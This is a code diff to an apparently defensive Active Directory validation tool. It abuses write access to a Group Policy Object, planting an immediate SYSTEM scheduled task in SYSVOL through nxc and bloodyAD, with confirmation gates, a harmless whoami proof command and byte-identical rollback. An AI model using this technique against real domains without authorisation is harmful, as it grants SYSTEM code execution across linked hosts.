@@ -13,10 +13,8 @@ intricate; flagged loudly here, not glossed over, the same honesty flag
                                                         any SYSVOL write)
     nxc smb <dc> --get-file  SYSVOL\\...\\ScheduledTasks.xml
                                                         (BASELINE snapshot, read
-                                                        before any mutation; a
-                                                        missing baseline is an
-                                                        honest "absent", never
-                                                        an error)
+                                                        before any mutation;
+                                                        missing baseline stops)
     nxc smb <dc> --put-file  <malicious ScheduledTasks.xml>
                                                         (an immediate SYSTEM
                                                         task running a
@@ -39,11 +37,8 @@ intricate; flagged loudly here, not glossed over, the same honesty flag
        weaker (write+version-only) proof is never silently indistinguishable
        from a confirmed one.
     ROLLBACK (byte-identical, the strongest possible confirmation):
-       nxc smb <dc> --put-file  the BASELINE bytes back (or a minimal valid
-                                 empty skeleton if none existed)
-       nxc smb <dc> --get-file  once more, byte-compare against baseline (or
-                                 confirm the malicious marker is absent when
-                                 no baseline existed)
+       nxc smb <dc> --put-file  the BASELINE bytes back
+       nxc smb <dc> --get-file  once more, byte-compare against baseline
        bloodyAD ... versionNumber bumped FORWARD again (never decremented --
                                  AD GPO versioning is monotonic; an explicit,
                                  honest limitation, not hidden)
@@ -74,6 +69,8 @@ from .. import netresolve
 import re
 import secrets
 import time
+import uuid
+from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any, Optional
 
@@ -95,16 +92,16 @@ _RE_GPO_VERSION_SET_OK = re.compile(
 # Numeric-extraction only (not a success/failure marker) -- parses a bloodyAD
 # attribute-read's echoed value, same spirit as acl_common.py's _RE_OWNER_VALUE.
 _RE_GPO_VERSION_VALUE = re.compile(r"versionNumber\s*[:=]\s*(-?\d+)", re.I)
-
-# A minimal, structurally-valid empty ScheduledTasks.xml -- restored in place
-# of a baseline that never existed, so rollback always leaves SYSVOL holding a
-# well-formed file rather than deleting it outright (UNVERIFIED precise clsid
-# convention -- pin in-lab, same flag as the rest of this module).
-_GPO_EMPTY_SKELETON = (
-    b'<ScheduledTasks clsid="{CC63F200-7309-4ba0-B154-A71CD118DBCC}">'
-    b'</ScheduledTasks>'
+_GUID = re.compile(
+    r"(?:\{[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-"
+    r"[0-9a-fA-F]{4}-[0-9a-fA-F]{12}\}|"
+    r"[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-"
+    r"[0-9a-fA-F]{4}-[0-9a-fA-F]{12})\Z"
 )
 
+
+def _validate_gpo_guid(value: Any) -> Optional[str]:
+    return None if isinstance(value, str) and _GUID.fullmatch(value) else "must be a GPO GUID"
 
 def _tool_errored(res: RunResult) -> bool:
     return bool(res.error) or res.timed_out or res.returncode is None
@@ -141,12 +138,21 @@ def _bloodyad_auth_argv(cfg, dc: str) -> list[str]:
 
 def _task_xml(marker: str) -> bytes:
     """A harmless, uniquely-marked proof task -- never a real payload."""
+    name = f"t3_gpo_abuse_{marker}"
+    uid = "{" + str(uuid.uuid5(uuid.NAMESPACE_OID, name)).upper() + "}"
+    changed = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S")
     return (
+        '<?xml version="1.0" encoding="utf-8"?>'
         '<ScheduledTasks clsid="{CC63F200-7309-4ba0-B154-A71CD118DBCC}">'
-        '<ImmediateTaskV2 clsid="{9756CCD6-41D8-4387-99CD-E29E29A27D39}" '
-        f'name="t3_gpo_abuse_{marker}" image="0">'
-        '<Properties action="C" name="t3_gpo_abuse" runAs="NT AUTHORITY\\SYSTEM">'
-        '<Task version="1.2"><Actions Context="Author"><Exec>'
+        '<ImmediateTaskV2 clsid="{9756B581-76EC-4169-9AFC-0CA8D43ADB5F}" '
+        f'name="{name}" image="2" changed="{changed}" uid="{uid}">'
+        f'<Properties action="C" name="{name}" runAs="NT AUTHORITY\\SYSTEM" '
+        'logonType="ServiceAccount">'
+        '<Task version="1.2"><Principals><Principal id="Author">'
+        '<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>'
+        '<RunLevel>HighestAvailable</RunLevel></Principal></Principals>'
+        '<Settings><Enabled>true</Enabled></Settings>'
+        '<Actions Context="Author"><Exec>'
         '<Command>cmd.exe</Command>'
         f'<Arguments>/c whoami &gt; C:\\Windows\\Temp\\t3_gpo_abuse_{marker}.txt'
         '</Arguments></Exec></Actions></Task></Properties></ImmediateTaskV2>'
@@ -165,8 +171,8 @@ class GpoAbuseExecutor(ValidationExecutor):
     eff = frozenset({states.S_ACL_CONTROL})
     recipe_ref = ("T3 GPO-ABUSE = dacledit read (confirm precondition GenericAll/"
                   "GenericWrite over the GPO AD object) ; DESTRUCTIVE-CONFIRM gate "
-                  "; nxc --get-file baseline ScheduledTasks.xml (absent is honest, "
-                  "not an error) ; nxc --put-file malicious immediate SYSTEM task ; "
+                  "; nxc --get-file baseline ScheduledTasks.xml (absent stops) ; "
+                  "nxc --put-file malicious immediate SYSTEM task ; "
                   "nxc --get-file readback = task write confirmed ; bloodyAD bump "
                   "versionNumber (best-effort) ; best-effort exercise poll if "
                   "linked_host given ; ROLLBACK byte-identical restore + versionNumber "
@@ -186,6 +192,7 @@ class GpoAbuseExecutor(ValidationExecutor):
                 recommended=entity.get("gpo_guid") or "",
                 rationale="The GPO identifier of the aranum ACL finding.",
                 required=True,
+                validator=_validate_gpo_guid,
             ),
             ParamSpec(
                 name="dc_host", kind="target_host",
@@ -224,7 +231,7 @@ class GpoAbuseExecutor(ValidationExecutor):
             "*** DESTRUCTIVE: warn-press-yes confirmation required (code-exec "
             "side effect) ***",
             f"nxc smb {dc} <auth> --get-file '{unc}' <out_dir>/baseline_tasks.xml  "
-            "(BASELINE snapshot -- absent is honest, not an error)",
+            "(BASELINE snapshot -- absent stops before any write)",
             f"nxc smb {dc} <auth> --put-file <out_dir>/malicious_tasks.xml '{unc}'  "
             "(immediate SYSTEM task, harmless uniquely-marked proof command)",
             f"nxc smb {dc} <auth> --get-file '{unc}' <readback>  (byte-compare = "
@@ -239,8 +246,8 @@ class GpoAbuseExecutor(ValidationExecutor):
         else:
             lines.append("no linked_host -> execution NOT independently "
                          "confirmed (advisory attached)")
-        lines.append("ROLLBACK: byte-identical restore of baseline (or empty "
-                     "skeleton) + versionNumber bumped forward again "
+        lines.append("ROLLBACK: byte-identical restore of baseline + "
+                     "versionNumber bumped forward again "
                      "(monotonic, never decremented)")
         return lines
 
@@ -292,9 +299,8 @@ class GpoAbuseExecutor(ValidationExecutor):
         gate["classifier"] = "approved"
         gate["op"] = "gpo_abuse_immediate_task"
 
-        # 3) BASELINE snapshot -- read BEFORE any mutation; absent is an
-        #    honest outcome, never an error (a GPO need not already have a
-        #    ScheduledTasks.xml) --------------------------------------------
+        # 3) BASELINE snapshot -- read BEFORE any mutation; absent stops until
+        #    a deletion-capable rollback adapter is available. --------------
         baseline_path = out_dir / "baseline_tasks.xml"
         base_get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                         "--get-file", unc, str(baseline_path)]
@@ -304,6 +310,12 @@ class GpoAbuseExecutor(ValidationExecutor):
         record("baseline_snapshot", base_get_argv, res, not _tool_errored(res),
               note=(f"baseline present ({len(baseline_bytes)} bytes)" if baseline_existed
                     else "baseline absent (no existing ScheduledTasks.xml)"))
+        if not baseline_existed:
+            # The current NXC transfer adapter cannot delete a newly created
+            # file. Restoring an empty skeleton would leave an artifact and
+            # must never be reported as verified cleanup.
+            errors.append("gpo_task_baseline_absent")
+            return self._artifact(steps, gate, mutation, None, False, errors)
 
         # 4) write the malicious ScheduledTasks.xml (an immediate SYSTEM task
         #    running a harmless, uniquely-marked proof command) + immediate
@@ -458,7 +470,10 @@ class GpoAbuseExecutor(ValidationExecutor):
                                           "bloodyAD versionNumber bumped forward "
                                           "again (monotonic, never decremented)")
 
-        restore_bytes = baseline_bytes if baseline_existed else _GPO_EMPTY_SKELETON
+        if not baseline_existed or baseline_bytes is None:
+            errors.append("rollback_unverified")
+            return
+        restore_bytes = baseline_bytes
         restore_source = out_dir / "restore_source_tasks.xml"
         restore_source.write_bytes(restore_bytes)
         put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
@@ -466,8 +481,7 @@ class GpoAbuseExecutor(ValidationExecutor):
         res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s)
         put_ran = not _tool_errored(res)
         record("rollback_restore_put", put_argv, res, put_ran,
-              note="baseline restored" if baseline_existed else
-                   "empty skeleton restored (no baseline existed)")
+              note="baseline restored")
 
         restore_readback = out_dir / "restore_readback_tasks.xml"
         get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
@@ -476,10 +490,7 @@ class GpoAbuseExecutor(ValidationExecutor):
         restored_bytes = (restore_readback.read_bytes()
                           if file_present_nonempty(str(restore_readback)) else None)
         bind_ok = restored_bytes is not None
-        if baseline_existed:
-            verified = bool(bind_ok and restored_bytes == baseline_bytes)
-        else:
-            verified = bool(bind_ok and marker.encode("utf-8") not in restored_bytes)
+        verified = bool(bind_ok and restored_bytes == baseline_bytes)
         record("rollback_verify_readback", get_argv, res, verified,
               note="byte-identical restore confirmed" if verified
                    else "restore not confirmed (unverified)")
